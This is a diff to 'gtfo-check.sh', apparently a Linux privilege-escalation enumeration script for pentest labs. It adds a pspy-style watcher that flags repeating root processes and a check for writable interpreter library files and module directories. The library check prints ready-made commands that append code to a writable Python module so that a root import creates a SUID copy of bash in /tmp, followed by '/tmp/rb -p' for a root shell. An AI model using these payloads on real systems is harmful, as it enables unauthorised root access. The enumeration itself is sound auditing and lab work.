@@ -1847,14 +1847,24 @@ zypper x' ;;
 LHOST="${LHOST:-10.10.14.1}"
 LPORT="${LPORT:-4444}"
 VERBOSE=0
-WATCH=0
+WATCH=0          # --scan-watch=N: seconds of process watching inside the normal scan
+WATCH_MIN=""     # --watch [minutes]: process watch only (pspy-style), then exit
+# Pause between two /proc sweeps of --watch. Lower catches shorter-lived
+# processes and costs more CPU. Override per run: WATCH_SLEEP=0.02 ./gtfo-check.sh --watch
+WATCH_SLEEP="${WATCH_SLEEP:-0.01}"
 
-for arg in "$@"; do
+case " $* " in *" --no-color "*) RED=''; GREEN=''; YELLOW=''; CYAN=''; BOLD=''; NC='' ;; esac
+while [ $# -gt 0 ]; do
+    arg="$1"
     case "$arg" in
         -v|--verbose) VERBOSE=1 ;;
-        --watch)      WATCH=60 ;;
-        --watch=*)    WATCH=${arg#--watch=}
-                      case "$WATCH" in ''|*[!0-9]*) echo "--watch needs a number of seconds" >&2; exit 2 ;; esac ;;
+        --watch)      # watch_procs runs (and exits) below, once the helpers it uses exist
+                      case "${2:-}" in ''|*[!0-9]*) WATCH_MIN=5 ;; *) shift; WATCH_MIN="${1:-5}" ;; esac ;;
+        --watch=*)    WATCH_MIN=${arg#--watch=}
+                      case "$WATCH_MIN" in ''|*[!0-9]*) echo "--watch needs a number of minutes" >&2; exit 2 ;; esac ;;
+        --scan-watch) WATCH=60 ;;
+        --scan-watch=*) WATCH=${arg#--scan-watch=}
+                      case "$WATCH" in ''|*[!0-9]*) echo "--scan-watch needs a number of seconds" >&2; exit 2 ;; esac ;;
         --no-color)   RED=''; GREEN=''; YELLOW=''; CYAN=''; BOLD=''; NC='' ;;
         -h|--help)
             cat <<'USAGE'
@@ -1864,8 +1874,13 @@ Usage: gtfo-check.sh [options]
 
   -v, --verbose   Also print recon context (kernel, mounts, root procs, all caps)
       --no-color  Disable ANSI colors (for piping to a file)
-      --watch[=N] Also watch the process list for N seconds (default 60) and
-                  report root processes that start meanwhile (cron jobs etc.)
+      --watch [MIN]  Only watch for new processes for MIN minutes (default 5),
+                  like pspy: prints every new process with time, UID and command
+                  line, then sums up what repeats and how often. A command root
+                  repeats is reported as CRITICAL. Ctrl-C ends it early.
+                  WATCH_SLEEP=0.01 sets the pause between sweeps (seconds).
+      --scan-watch[=N]  During the normal scan, also watch the process list for
+                  N seconds (default 60) and report new root processes
   -h, --help      Show this help
 
 Environment:
@@ -1880,6 +1895,7 @@ plain copy-paste block containing only the commands.
 USAGE
             exit 0 ;;
     esac
+    shift
 done
 
 ME=$(id -un 2>/dev/null || whoami 2>/dev/null)
@@ -2319,6 +2335,178 @@ cap_list() {
     printf '%s\n' "$input" | head -n "$max" | sed 's/^/  /'
     [ "$n" -gt "$max" ] && printf '  ... and %s more\n' "$((n - max))"
 }
+
+
+# Interpreter library trees: every program in that language loads from here.
+LIB_ROOTS="/usr/lib/python* /usr/lib64/python* /usr/local/lib/python* /usr/lib/pymodules /usr/lib/pypy* /usr/lib/perl* /usr/lib/*/perl* /usr/share/perl* /usr/local/lib/perl* /usr/local/share/perl* /usr/lib/ruby* /usr/lib64/ruby* /usr/share/ruby* /usr/local/lib/ruby* /usr/local/share/ruby* /var/lib/gems"
+
+# script_import_hits FILE: for a readable Python script, print the library files
+# behind its import lines that you can write ("module -> file"). Reads only.
+script_import_hits() {
+    local f="$1" mods m mf
+    [ -f "$f" ] && [ -r "$f" ] || return 1
+    case "$f" in *.py) ;; *) head -c 80 "$f" 2>/dev/null | head -1 | grep -q python || return 1 ;; esac
+    mods=$(grep -E '^[[:space:]]*(import|from)[[:space:]]+[A-Za-z_]' "$f" 2>/dev/null \
+        | sed -E 's/^[[:space:]]*from[[:space:]]+([A-Za-z0-9_.]+).*/\1/; s/^[[:space:]]*import[[:space:]]+//; s/[[:space:]]+as[[:space:]]+[A-Za-z0-9_]+//g' \
+        | tr ',' '\n' | sed -E 's/[[:space:]]//g; s/\..*//' | grep -E '^[A-Za-z_][A-Za-z0-9_]*$' | sort -u | head -40)
+    [ -n "$mods" ] || return 1
+    for m in $mods; do
+        # shellcheck disable=SC2086
+        for mf in $(find $LIB_ROOTS "$(dirname "$f")" -maxdepth 3 \( -name "$m.py" -o -path "*/$m/__init__.py" \) 2>/dev/null | head -8); do
+            [ -w "$mf" ] && printf '%s -> %s\n' "$m" "$mf"
+        done
+    done | sort -u | grep .
+}
+
+# ======================= PROCESS WATCH (pspy in bash) ==============
+# Reads /proc in a tight loop and prints every process that was not there on
+# the sweep before. Nothing is started, changed or written.
+watch_procs() {
+    local minutes="${1:-5}" end now ts pid uid ppid cmd comm k v rest key p n
+    local -A seen pwname first last count
+    case "$minutes" in ''|*[!0-9]*) minutes=5 ;; esac
+    if [ "${BASH_VERSINFO[0]:-0}" -lt 4 ]; then
+        echo "--watch needs bash 4 or newer" >&2; return 1
+    fi
+    while IFS=: read -r k _ v _; do [ -n "$v" ] && pwname[$v]=$k; done < /etc/passwd 2>/dev/null
+    _now() { if [ "${BASH_VERSINFO[0]}${BASH_VERSINFO[1]}" -ge 42 ]; then printf -v "$1" '%(%s)T' -1; else printf -v "$1" '%s' "$(date +%s)"; fi; }
+    _hms() { if [ "${BASH_VERSINFO[0]}${BASH_VERSINFO[1]}" -ge 42 ]; then printf -v "$1" '%(%H:%M:%S)T' "$2"; else printf -v "$1" '%s' "$(date -d "@$2" +%H:%M:%S 2>/dev/null || date +%H:%M:%S)"; fi; }
+    _now now; end=$((now + minutes * 60))
+
+    printf '%b\n' "${BOLD}gtfo-check --watch: new processes for ${minutes} min (Ctrl-C ends it early)${NC}"
+    echo "  This sweeps /proc every ${WATCH_SLEEP}s and keeps one CPU core busy while it runs."
+    echo "  Lower the pause to catch shorter processes, raise it to be quieter:"
+    echo "    WATCH_SLEEP=0.005 $0 --watch $minutes     # or 0.2"
+    echo "  A process that lives shorter than one sweep can be missed."
+    echo
+    printf '  %-8s %-6s %-12s %s\n' TIME UID USER COMMAND
+
+    for p in /proc/[0-9]*; do seen[${p#/proc/}]=1; done
+    local wfd="" sweeps=0
+    { exec {wfd}<> <(:); } 2>/dev/null || wfd=""     # an idle descriptor: "read -t" on it is a pause without a fork
+    WATCH_STOP=0
+    trap 'WATCH_STOP=1' INT
+    while [ "$WATCH_STOP" -eq 0 ]; do
+        _now now; [ "$now" -ge "$end" ] && break
+        for p in /proc/[0-9]*; do
+            pid=${p#/proc/}
+            [ -n "${seen[$pid]:-}" ] && continue
+            seen[$pid]=1
+            uid=""; ppid=""
+            { while read -r k v rest; do
+                case "$k" in PPid:) ppid=$v ;; Uid:) uid=$v; break ;; esac
+            done < "$p/status"; } 2>/dev/null
+            [ -n "$uid" ] || continue
+            [ "$ppid" = "$$" ] && continue          # our own helpers
+            cmd=$( { tr '\0' ' ' < "$p/cmdline"; } 2>/dev/null)
+            cmd=${cmd% }
+            if [ -z "$cmd" ]; then
+                comm=""
+                { read -r _ comm _ < "$p/stat"; } 2>/dev/null
+                cmd="[${comm//[()]/}]"
+                [ "$cmd" = "[]" ] && continue
+            fi
+            _hms ts "$now"
+            if [ "$uid" = "0" ]; then
+                printf '%b\n' "  $ts ${RED}$(printf '%-6s %-12s' "$uid" ROOT)${NC} $cmd"
+            else
+                printf '  %s %-6s %-12s %s\n' "$ts" "$uid" "${pwname[$uid]:-?}" "$cmd"
+            fi
+            key="$uid|$cmd"
+            [ -n "${first[$key]:-}" ] || first[$key]=$now
+            last[$key]=$now
+            count[$key]=$(( ${count[$key]:-0} + 1 ))
+        done
+        # forget PIDs that are gone, so a reused PID counts as new
+        sweeps=$((sweeps + 1))
+        if [ $((sweeps % 20)) -eq 0 ]; then
+            for pid in "${!seen[@]}"; do [ -d "/proc/$pid" ] || unset "seen[$pid]"; done
+        fi
+        if [ -n "$wfd" ]; then read -r -t "$WATCH_SLEEP" -u "$wfd" _ 2>/dev/null
+        else sleep "$WATCH_SLEEP" 2>/dev/null || sleep 1; fi
+    done
+    trap - INT
+
+    # ---- summary ----
+    local rep_root="" rep_other="" once_root="" span iv line c
+    for key in "${!count[@]}"; do
+        c=${count[$key]}; uid=${key%%|*}; cmd=${key#*|}
+        if [ "$c" -ge 2 ]; then
+            span=$(( ${last[$key]} - ${first[$key]} )); iv=$(( span / (c - 1) ))
+            _hms ts "${first[$key]}"; line="$c"$'\t'"$iv"$'\t'"$ts"
+            _hms ts "${last[$key]}";  line="$line"$'\t'"$ts"$'\t'"$uid"$'\t'"$cmd"
+            case "$cmd" in sleep\ *|/bin/sleep\ *|/usr/bin/sleep\ *|\[*\]) continue ;; esac   # a pause or kernel thread is no job
+            if [ "$uid" = "0" ]; then rep_root="$rep_root$line"$'\n'; else rep_other="$rep_other$line"$'\n'; fi
+        elif [ "$uid" = "0" ]; then
+            _hms ts "${first[$key]}"; once_root="$once_root$ts  $cmd"$'\n'
+        fi
+    done
+    _fmt_rep() {
+        sort -t"$(printf '\t')" -k1,1nr | while IFS=$'\t' read -r c iv t1 t2 uid cmd; do
+            [ -n "$c" ] || continue
+            if [ "$iv" -ge 120 ]; then n="about every $(( (iv + 30) / 60 )) min"; elif [ "$iv" -lt 1 ]; then n="in bursts"; else n="about every ${iv}s"; fi
+            printf '  %sx  %s  (first %s, last %s)  uid %s %s\n      %s\n' "$c" "$n" "$t1" "$t2" "$uid" "$([ "$uid" = 0 ] && echo ROOT || echo "${pwname[$uid]:-?}")" "$cmd"
+        done
+    }
+    echo
+    echo "━━━ SUMMARY ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━"
+    if [ -n "$rep_root" ]; then
+        echo
+        printf '%b\n' "${RED}${BOLD}━━━ CRITICAL — root runs this again and again (a scheduled root job)${NC}"
+        printf '%s' "$rep_root" | _fmt_rep
+        echo
+        echo "  A job root repeats is a way to root as soon as you control anything it uses:"
+        echo "  the script, a file or directory it reads, a command it finds through PATH,"
+        echo "  or a module it imports. What you can write of it right now:"
+        local any=0 tok r hits
+        while IFS=$'\t' read -r _ _ _ _ _ cmd; do
+            [ -n "$cmd" ] || continue
+            for tok in $cmd; do
+                case "$tok" in /*) ;; *) continue ;; esac
+                tok=${tok%%[;|&>]*}
+                [ -e "$tok" ] || [ -e "$(dirname "$tok")" ] || continue
+                if r=$(why_writable "$tok"); then
+                    any=1; printf '%b\n' "    ${RED}$tok${NC}: $r"
+                    echo "      \$ ls -l $tok"
+                fi
+                if hits=$(script_import_hits "$tok"); then
+                    any=1
+                    printf '%s\n' "$hits" | while IFS= read -r line; do
+                        printf '%b\n' "    $tok imports ${RED}${line}${NC}  (file is writable by you)"
+                    done
+                    echo "      run the scan without --watch: it lists these files with what to do next"
+                elif [ -f "$tok" ] && [ ! -r "$tok" ]; then
+                    echo "    $tok: not readable by you ($(ls -l "$tok" 2>/dev/null | awk '{print $1, $3":"$4}'))"
+                fi
+            done
+        done <<< "$rep_root"
+        [ "$any" -eq 0 ] && echo "    nothing writable found from the command line alone: read the script and what it calls"
+        printf '%s' "$rep_root" | while IFS=$'\t' read -r _ _ _ _ _ cmd; do
+            for tok in $cmd; do case "$tok" in /*) [ -f "$tok" ] && [ -r "$tok" ] && case "$tok" in /bin/*|/usr/bin/*|/sbin/*|/usr/sbin/*) ;; *) echo "      \$ cat $tok" ;; esac ;; esac; done
+        done | sort -u | head -6
+    else
+        echo
+        echo "  No command was started by root more than once. Watch longer than the job's"
+        echo "  interval (cron runs at most once a minute; many jobs run every 5 or 10)."
+    fi
+    if [ -n "$once_root" ]; then
+        echo
+        printf '%b\n' "${YELLOW}━━━ root started once${NC}"
+        printf '%s' "$once_root" | sort | head -25 | sed 's/^/  /'
+    fi
+    if [ -n "$rep_other" ]; then
+        echo
+        printf '%b\n' "${CYAN}━━━ repeated by other accounts${NC}"
+        printf '%s' "$rep_other" | _fmt_rep | head -30
+    fi
+    echo
+    echo "  watched $minutes min at ${WATCH_SLEEP}s per sweep; ${#count[@]} different commands seen"
+}
+
+if [ -n "$WATCH_MIN" ]; then
+    watch_procs "$WATCH_MIN"
+    exit 0
+fi
 
 # --- Cache heavy scans (each runs ONCE with timeout) ---
 SUID_CACHE=$(timeout 30 find / -perm -4000 -type f -not -path "/snap/*" -exec ls -la {} \; 2>/dev/null)
@@ -4300,6 +4488,120 @@ Root picks up whatever is placed here: config drop-ins, hooks, or programs found
         "ls -ld $(printf '%s' "$CFG_DIRS_W" | head -3 | awk '{printf "%s ", $1}')"
 fi
 
+# ============ INTERPRETER LIBRARIES YOU CAN WRITE (import hijack) ====
+# A module root's scripts import is code root runs. Two ways in: a library
+# file you can change, or a directory on the module search path where you can
+# place a module of your own. Reads permissions only.
+check_writable_libs() {
+    [ "$IS_ROOT" -eq 1 ] && return 0
+    local LIBW="" LIBD="" f d r py pyreal PY_DONE="" MODP_BAD="" core=0 n=0 detail="" cmds="" imp base mod users
+    # shellcheck disable=SC2086
+    LIBW=$(timeout 25 find $LIB_ROOTS -xdev -type f \( -perm -0002 -o -perm -0020 -o -user "$ME" \) \
+            ! -path '*/__pycache__/*' 2>/dev/null \
+        | while IFS= read -r f; do [ -w "$f" ] && printf '%s\n' "$f"; done | sort -u | head -60)
+    # shellcheck disable=SC2086
+    LIBD=$(timeout 15 find $LIB_ROOTS -xdev -type d \( -perm -0002 -o -perm -0020 -o -user "$ME" \) 2>/dev/null \
+        | while IFS= read -r d; do [ -w "$d" ] && printf '%s\n' "$d"; done | sort -u | head -20)
+
+    if [ -n "$LIBW" ]; then
+        # scripts that are likely run by someone else: where do these modules get imported?
+        local CAND
+        CAND=$(timeout 10 find /opt /srv /usr/local/bin /usr/local/sbin /etc/cron.d /etc/cron.daily /etc/cron.hourly \
+                /etc/cron.weekly /etc/cron.monthly /var/www /home /root -maxdepth 4 -xdev -type f -readable -size -300k \
+                \( -name '*.py' -o -path '/etc/cron*' -o -path '/usr/local/*bin/*' \) ! -path "$HOME/*" \
+                ! -path '*/site-packages/*' ! -path '*/dist-packages/*' ! -path '*/node_modules/*' 2>/dev/null | head -300)
+        while IFS= read -r f; do
+            [ -n "$f" ] || continue
+            n=$((n + 1)); [ "$n" -le 12 ] || continue
+            base=${f##*/}
+            detail="${detail}$(ls -l "$f" 2>/dev/null)
+"
+            case "$f" in
+                *.py)
+                    mod=${base%.py}; [ "$mod" = "__init__" ] && { mod=${f%/__init__.py}; mod=${mod##*/}; }
+                    case "$base" in os.py|site.py|sitecustomize.py|usercustomize.py|codecs.py|io.py|abc.py|stat.py|types.py|re.py|posixpath.py|genericpath.py|warnings.py|linecache.py|_collections_abc.py|encodings|__init__.py)
+                        case "$f" in */encodings/*|*/os.py|*/site.py|*/sitecustomize.py|*/codecs.py|*/io.py|*/abc.py|*/stat.py|*/types.py|*/re.py|*/posixpath.py|*/genericpath.py|*/warnings.py|*/linecache.py|*/_collections_abc.py)
+                            core=1; detail="${detail}    loaded by every $(printf '%s' "$f" | grep -oE 'python[0-9.]*' | head -1) program at start-up, whoever runs it
+" ;; esac ;;
+                    esac
+                    users=""
+                    [ -n "$CAND" ] && users=$(printf '%s\n' "$CAND" | xargs -r -d '\n' grep -lE "^[[:space:]]*(import[[:space:]]+([A-Za-z0-9_.]+[[:space:]]*,[[:space:]]*)*$mod([[:space:],.]|\$)|from[[:space:]]+$mod([[:space:].]))" 2>/dev/null | head -4)
+                    if [ -n "$users" ]; then
+                        while IFS= read -r imp; do
+                            detail="${detail}    imported by $imp  ($(stat -c '%U:%G %A' "$imp" 2>/dev/null))
+"
+                            [ "$(stat -c %u "$imp" 2>/dev/null)" = "0" ] && core=1
+                        done <<< "$users"
+                    fi
+                    if [ "$n" -le 3 ]; then
+                        cmds="${cmds}# $f: keep a copy, add one line, wait for a root program to import it
+cp -p $f /tmp/$base.orig
+echo 'import os; os.getuid()==0 and os.system(\"cp /bin/bash /tmp/rb; chmod 4755 /tmp/rb\")' >> $f
+ls -l /tmp/rb && /tmp/rb -p
+cp -p /tmp/$base.orig $f    # put the original back afterwards
+"
+                    fi ;;
+                *.pyc|*.so|*.pm|*.pl|*.rb)
+                    detail="${detail}    compiled or non-Python module: replace or extend it in its own language
+" ;;
+            esac
+        done <<< "$LIBW"
+        [ "$n" -gt 12 ] && detail="${detail}... and $((n - 12)) more
+"
+        add_finding "$([ "$core" -eq 1 ] && echo CRIT || echo HIGH)" \
+            "Interpreter library files you can change (import hijack)" \
+            "$(printf '%s' "$detail" | sed 's/^/  /')
+A program that imports one of these runs your addition with its own rights. It becomes root
+the moment a root job (cron, service, sudo-allowed script) imports the module.
+The line below only acts when the importing process is root, so other users are not disturbed.
+Which root script imports it, and how often, shows in:  $0 --watch 5" \
+            "${cmds}$0 --watch 5    # see which root job imports it"
+    fi
+
+    # Directories on the module search path (place a new module there).
+    for py in /usr/bin/python /usr/bin/python[0-9]* /usr/local/bin/python[0-9]* /usr/bin/pypy* $(command -v python 2>/dev/null) $(command -v python2 2>/dev/null) $(command -v python3 2>/dev/null); do
+        [ -x "$py" ] || continue
+        case "$py" in *-config|*m-config|*-dbg) continue ;; esac
+        pyreal=$(readlink -f "$py")
+        case " $PY_DONE " in *" $pyreal "*) continue ;; esac
+        PY_DONE="$PY_DONE $pyreal"
+        while IFS= read -r d; do
+            case "$d" in /*) ;; *) continue ;; esac
+            case "$d" in "$HOME"/*) continue ;; esac
+            r=$(why_writable "$d") && MODP_BAD="${MODP_BAD}$py sys.path: $d  ($r)
+"
+        done < <(timeout 5 "$py" -E -s -c 'import sys; print("\n".join(sys.path))' 2>/dev/null)
+    done
+    if command -v perl >/dev/null 2>&1; then
+        while IFS= read -r d; do
+            case "$d" in /*) ;; *) continue ;; esac
+            r=$(why_writable "$d") && MODP_BAD="${MODP_BAD}perl @INC: $d  ($r)
+"
+        done < <(env -u PERL5LIB -u PERL5OPT perl -e 'print join("\n", @INC), "\n"' 2>/dev/null)
+    fi
+    if command -v ruby >/dev/null 2>&1; then
+        while IFS= read -r d; do
+            case "$d" in /*) ;; *) continue ;; esac
+            r=$(why_writable "$d") && MODP_BAD="${MODP_BAD}ruby \$LOAD_PATH: $d  ($r)
+"
+        done < <(env -u RUBYLIB -u RUBYOPT timeout 5 ruby -e 'puts $LOAD_PATH' 2>/dev/null)
+    fi
+    while IFS= read -r d; do
+        [ -n "$d" ] || continue
+        case "$MODP_BAD" in *": $d  ("*) continue ;; esac
+        MODP_BAD="${MODP_BAD}library directory: $d  (directory is writable by you)
+"
+    done <<< "$LIBD"
+    [ -n "$MODP_BAD" ] && add_finding HIGH "Interpreter module directory you can write" \
+        "$(printf '%s' "$MODP_BAD" | grep -v '^$' | sort -u | cap_list 10)
+Every Python/Perl/Ruby program started by root imports from these directories, so a module
+placed here under a name a root script imports (or a file replaced here) is loaded by root.
+An earlier directory on the path wins over a later one.
+Which root script runs, and what it imports, shows in:  $0 --watch 5" \
+        "python3 -c 'import sys; print(sys.path)' 2>/dev/null || python -c 'import sys; print(sys.path)'
+$0 --watch 5    # see which root job runs and what it imports"
+}
+
 # ============ SEARCH PATHS ROOT INHERITS (PATH, PYTHONPATH, ...) ====
 # A directory you control in a search path used by root is a place to
 # answer a lookup first. Directories that do not exist yet count too.
@@ -4354,32 +4656,7 @@ Commands, modules or libraries looked up through this variable are found in your
 before the real location." \
         "grep -rnE '(PATH|PYTHONPATH|PERL5LIB|LD_LIBRARY_PATH)=' /etc/environment /etc/default /etc/crontab /etc/cron.d /etc/systemd/system 2>/dev/null"
 
-    # Module search paths of the interpreters root scripts run under.
-    MODP_BAD=""
-    PY_DONE=""
-    for py in /usr/bin/python3 /usr/bin/python $(command -v python3 2>/dev/null); do
-        [ -x "$py" ] || continue
-        case " $PY_DONE " in *" $(readlink -f "$py") "*) continue ;; esac
-        PY_DONE="$PY_DONE $(readlink -f "$py")"
-        while IFS= read -r d; do
-            case "$d" in /*) ;; *) continue ;; esac
-            case "$d" in "$HOME"/*) continue ;; esac
-            r=$(why_writable "$d") && MODP_BAD="${MODP_BAD}$py sys.path: $d  ($r)
-"
-        done < <("$py" -I -c 'import sys; print("\n".join(sys.path))' 2>/dev/null)
-    done
-    if command -v perl >/dev/null 2>&1; then
-        while IFS= read -r d; do
-            case "$d" in /*) ;; *) continue ;; esac
-            r=$(why_writable "$d") && MODP_BAD="${MODP_BAD}perl @INC: $d  ($r)
-"
-        done < <(env -u PERL5LIB -u PERL5OPT perl -e 'print join("\n", @INC), "\n"' 2>/dev/null)
-    fi
-    [ -n "$MODP_BAD" ] && add_finding HIGH "Interpreter module directory you can write" \
-        "$(printf '%s' "$MODP_BAD" | grep -v '^$' | sort -u | cap_list 8)
-Every Python/Perl program started by root imports from these directories, so a module placed
-here is loaded by root-run scripts (cron jobs, sudo-allowed scripts, services)." \
-        "python3 -c 'import sys; print(sys.path)'"
+    check_writable_libs
 fi
 
 # ========================= UNIX SOCKETS ============================
